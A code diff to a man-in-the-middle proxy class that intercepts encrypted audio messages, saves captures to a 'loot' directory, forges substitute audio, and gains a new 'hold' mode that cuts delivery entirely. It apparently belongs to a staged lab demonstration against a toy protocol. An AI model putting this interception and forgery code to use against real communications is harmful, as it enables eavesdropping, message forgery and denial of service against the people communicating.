@@ -67,12 +67,16 @@ class MitmProxy:
         listen_port: int,
         target_host: str,
         target_port: int,
-        mode: str = "passive",          # "passive" or "active"
+        mode: str = "passive",          # "passive" | "active" | "hold"
         transform=None,                 # callable(real_audio) -> substitute_audio
         loot_dir: str = "captures",
         listen_host: str = "0.0.0.0",
     ):
-        assert mode in ("passive", "active")
+        # passive = eavesdrop, still deliver the original to the receiver.
+        # active  = replace the audio and deliver the forgery immediately.
+        # hold    = CUT the channel: intercept but deliver NOTHING; the receiver
+        #           only gets a message when the attacker forges one (Phase 4).
+        assert mode in ("passive", "active", "hold")
         self.listen_host = listen_host
         self.listen_port = listen_port
         self.target_host = target_host
@@ -140,7 +144,11 @@ class MitmProxy:
         print(f"[proxy] saved observed audio -> {real_path}")
 
         # (3) choose what to relay
-        if self.mode == "passive":
+        out_wire = None
+        if self.mode == "hold":
+            forwarded_audio = b""   # channel is cut: deliver nothing
+            print("[proxy] hold: channel CUT — receiver gets nothing until a forgery")
+        elif self.mode == "passive":
             forwarded_audio = real_audio
             out_wire = protocol.pack(key, nonce, ciphertext, tag, cipher)  # unchanged
             print("[proxy] passive: relaying the original message unchanged")
@@ -154,14 +162,15 @@ class MitmProxy:
             out_wire = protocol.pack(key, n2, ct2, tag2, cipher)
             print("[proxy] re-encrypted substitute with the same key")
 
-        # (4) relay to the real receiver
-        try:
-            with socket.create_connection((self.target_host, self.target_port),
-                                          timeout=10) as fwd:
-                fwd.sendall(out_wire)
-            print(f"[proxy] relayed to {self.target_host}:{self.target_port}")
-        except Exception as exc:
-            print(f"[proxy] could not relay to receiver: {exc}")
+        # (4) relay to the real receiver (unless the channel is cut)
+        if out_wire is not None:
+            try:
+                with socket.create_connection((self.target_host, self.target_port),
+                                              timeout=10) as fwd:
+                    fwd.sendall(out_wire)
+                print(f"[proxy] relayed to {self.target_host}:{self.target_port}")
+            except Exception as exc:
+                print(f"[proxy] could not relay to receiver: {exc}")
 
         with self._lock:
             self._intercepts.append(
